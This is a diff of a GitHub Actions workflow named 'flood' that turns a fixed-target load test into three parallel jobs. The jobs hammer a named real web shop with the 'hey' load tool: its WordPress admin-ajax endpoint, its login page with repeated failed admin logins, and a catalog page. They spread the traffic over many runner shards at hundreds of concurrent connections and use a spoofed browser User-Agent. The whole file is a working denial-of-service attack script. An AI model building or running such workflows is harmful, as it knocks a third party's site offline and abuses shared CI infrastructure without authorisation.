@@ -2,43 +2,59 @@ name: flood
 on:
   workflow_dispatch:
     inputs:
-      url:
-        description: "Target URL"
-        required: true
-        default: "https://rokoparts.nl/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=1"
       seconds:
-        description: "Duration per worker (seconds)"
+        description: "Duration (seconds)"
         required: false
-        default: "180"
-      workers:
-        description: "Concurrent workers"
-        required: false
-        default: "200"
+        default: "240"
 
 jobs:
-  flood:
+  ajax:
     runs-on: ubuntu-latest
     strategy:
       fail-fast: false
-      max-parallel: 10
       matrix:
-        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10]
+        shard: [1, 2, 3, 4, 5, 6, 7, 8]
     steps:
-      - name: install hey
-        run: go install github.com/rakyll/hey@latest
-
-      - name: smoke test
-        run: |
-          export PATH="$PATH:$(go env GOPATH)/bin"
-          hey -n 5 -c 1 -t 20 \
-            -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-            "${{ inputs.url }}"
-
+      - run: go install github.com/rakyll/hey@latest
       - name: flood
         run: |
           export PATH="$PATH:$(go env GOPATH)/bin"
-          hey -z "${{ inputs.seconds }}s" -c ${{ inputs.workers }} -t 60 \
+          hey -z "${{ inputs.seconds }}s" -c 250 -t 30 \
             -disable-keepalive -disable-compression \
             -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
-            -H "Accept-Language: nl-NL,nl;q=0.9" \
-            "${{ inputs.url }}"
+            "https://rokoparts.nl/wp-admin/admin-ajax.php"
+
+  login:
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6]
+    steps:
+      - run: go install github.com/rakyll/hey@latest
+      - name: flood
+        run: |
+          export PATH="$PATH:$(go env GOPATH)/bin"
+          hey -z "${{ inputs.seconds }}s" -c 100 -t 60 -m POST \
+            -T "application/x-www-form-urlencoded" \
+            -d "log=admin&pwd=WrongPass123&wp-submit=Log+In&redirect_to=%2F&testcookie=1" \
+            -disable-keepalive -disable-compression \
+            -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
+            -H "Cookie: wordpress_test_cookie=WP+Cookie+check" \
+            "https://rokoparts.nl/wp-login.php"
+
+  catalog:
+    runs-on: ubuntu-latest
+    strategy:
+      fail-fast: false
+      matrix:
+        shard: [1, 2, 3, 4]
+    steps:
+      - run: go install github.com/rakyll/hey@latest
+      - name: flood
+        run: |
+          export PATH="$PATH:$(go env GOPATH)/bin"
+          hey -z "${{ inputs.seconds }}s" -c 150 -t 60 \
+            -disable-keepalive -disable-compression \
+            -H "User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36" \
+            "https://rokoparts.nl/?oo24_live_catalog=1&category=100002&category_name=Motor&cb=1"
